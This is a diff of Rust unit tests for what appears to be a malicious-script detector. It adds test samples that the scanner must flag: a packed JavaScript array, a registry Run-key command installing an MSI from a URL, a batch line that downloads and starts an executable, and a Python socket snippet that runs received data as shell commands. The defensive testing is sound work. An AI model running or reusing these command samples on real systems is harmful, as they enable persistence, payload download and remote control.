@@ -2353,6 +2353,12 @@ fn hidden_and_node_scripts_are_flagged() {
     assert!(hit(junk.as_bytes(), ".js", made) && !hit(junk.replace("eval(x)", "document.eval(x)").as_bytes(), ".js", made));
     let map = format!("eval(x)\n//# sourceMappingURL=data:application/json;base64,{}", "eyJ2".repeat(10_000));
     assert!(!hit(map.as_bytes(), ".js", made)); // a library's debug data is one long comment
+    let packed = format!("// godot bridge\nvar a = [\n{}];\nx.charCodeAt(0)", format!("\"{}\",\n", "k3J9xQ".repeat(20)).repeat(400));
+    assert!(hit(packed.as_bytes(), ".js", runs));
+    assert!(!hit(format!("{packed}; module.exports = a").as_bytes(), ".js", runs)); // a library's own data
+    assert!(!hit(packed.replace("k3J9", "a b ").as_bytes(), ".js", runs)); // lines of ordinary text
+    let later = r"reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v a /d msiexec /i https://x/a.msi";
+    assert!(hit(later.as_bytes(), ".cmd", "runs later") && !hit(later.replace("msiexec", "app").as_bytes(), ".cmd", "runs later"));
     let fetch = "@curl -o %temp%\\a.exe http://x/a.exe\nstart %temp%\\a.exe";
     assert!(hit(fetch.as_bytes(), ".bat", "Downloads and runs") && !hit(fetch.replace("start ", "echo ").as_bytes(), ".bat", "Downloads and runs"));
     let shell = "s=socket.socket(); s.connect(a); s.send(gethostname()); subprocess.run(s.recv(99), shell=True)";
